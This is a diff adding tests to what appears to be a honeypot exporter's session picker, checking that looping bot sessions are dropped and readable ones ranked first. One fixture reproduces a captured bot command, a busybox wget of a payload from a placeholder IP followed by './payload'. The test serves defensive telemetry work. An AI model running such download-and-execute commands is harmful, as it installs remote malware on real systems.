@@ -646,3 +646,91 @@ def test_the_payload_names_its_sensor():
         {name: [] for name in live_export.QUERIES}, None, sensor_name="arapuca-au-sydney-1"
     )
     assert payload["sensor"] == "arapuca-au-sydney-1"
+
+
+def _loop_rows(command, count=200):
+    return [
+        {
+            "command": command,
+            "seq": seq,
+            "since_prev_ms": 0,
+            "src_ip": "195.178.110.7",
+            "event_type": "telnet.command",
+            "geo.country_iso": "AD",
+            "timestamp": 1_700_000_000_000 + seq,
+        }
+        for seq in range(1, count + 1)
+    ]
+
+
+def test_readable_lines_ignores_withheld_commands_and_repeats():
+    session = {
+        "commands": [
+            {"command": "[command withheld]"},
+            {"command": "busybox [arguments withheld]"},
+            {"command": "busybox [arguments withheld]"},
+            {"command": "uname -a"},
+        ]
+    }
+    assert live_export.readable_lines(session) == 2
+
+
+def test_collect_sessions_drops_a_bot_looping_one_withheld_line(monkeypatch):
+    # The picker of 17 December 2026: the busiest sessions were bots typing
+    # one line 200 times, and the replay showed nothing readable.
+    loops = {
+        "01JBQ3AAAAAA": _loop_rows("/bin/busybox wget http://198.51.100.9/x"),
+        "01JBQ3BBBBBB": _loop_rows("./payload"),
+    }
+
+    def _rows_for(query, **_kwargs):
+        for session_id, rows in loops.items():
+            if session_id in query:
+                return rows
+        return _session_rows()
+
+    monkeypatch.setattr(live_export, "run_nrql", _rows_for)
+    results = {
+        "top_sessions": [
+            {"facet": "01JBQ3AAAAAA", "commands": 200},
+            {"facet": "01JBQ3BBBBBB", "commands": 200},
+            {"facet": "01JBQ3CCCCCC", "commands": 4},
+        ]
+    }
+    sessions = live_export.collect_sessions(_api(), results)
+    assert len(sessions) == 1
+    assert sessions[0]["commands"][0]["command"] == "uname -a"
+
+
+def test_collect_sessions_offers_the_most_readable_first(monkeypatch):
+    # Six busy sessions with three readable lines each and one quieter session
+    # with five: the quieter one still makes the picker, because readable
+    # comes before busy.
+    rich = [*_session_rows(), *_session_rows()]
+    rich[4] = {**rich[4], "command": "id"}
+    rich[5] = {**rich[5], "command": "ps"}
+
+    ids = [f"01JBQ3BVSY{index}" for index in range(6)]
+    firsts = ["whoami", "hostname", "uptime", "pwd", "ls", "w"]
+
+    def _rows_for(query, **_kwargs):
+        if "'01JBQ3RRRRRR'" in query:
+            return rich
+        rows = _session_rows()
+        for session_id, first in zip(ids, firsts, strict=True):
+            if f"'{session_id}'" in query:
+                # A different first command per session, so none is read as
+                # a repeat of another; still three readable lines each.
+                rows[0] = {**rows[0], "command": first}
+        return rows
+
+    monkeypatch.setattr(live_export, "run_nrql", _rows_for)
+    results = {
+        "top_sessions": [
+            *({"facet": session_id, "commands": 100} for session_id in ids),
+            {"facet": "01JBQ3RRRRRR", "commands": 8},
+        ]
+    }
+    sessions = live_export.collect_sessions(_api(), results)
+    assert len(sessions) == live_export.REPLAY_SESSIONS
+    assert any(live_export.readable_lines(item) == 5 for item in sessions)
